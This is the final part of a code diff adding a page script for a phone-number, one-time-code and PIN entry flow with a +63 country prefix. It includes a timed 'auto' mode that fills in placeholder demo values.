+    syncNext();
+  }
+
+  var t=q.get('t');
+  if(t&&$(t)){
+    if(t==='p4'){
+      if(pd.length===10){maskEl.textContent='+63'+pd.slice(0,3)+'****'+pd.slice(7,10)}
+      show(t);
+      setTimeout(function(){try{otin.focus()}catch(e){}},80);
+    }else{
+      show(t);
+      if(t==='p3'){setTimeout(caretEnd,80)}
+    }
+  }else if(q.has('auto')){
+    show('s0');
+    setTimeout(function(){show('s1')},200);
+    setTimeout(function(){
+      if(!pd){pd='9591234554';phone.value=fmt(pd);syncNext()}
+      show('p3');
+    },520);
+    setTimeout(submit,760);
+    setTimeout(function(){od='123456';syncBx()},2560);
+    setTimeout(function(){md='1234';syncDots()},2760);
+  }else{
+    show('s0');
+    setTimeout(function(){show('s1')},900);
+    setTimeout(function(){
+      show('p3');
+      setTimeout(function(){try{phone.focus()}catch(e){}},220);
+    },3300);
+  }
+})();
+</script>
+</body>
+</html>
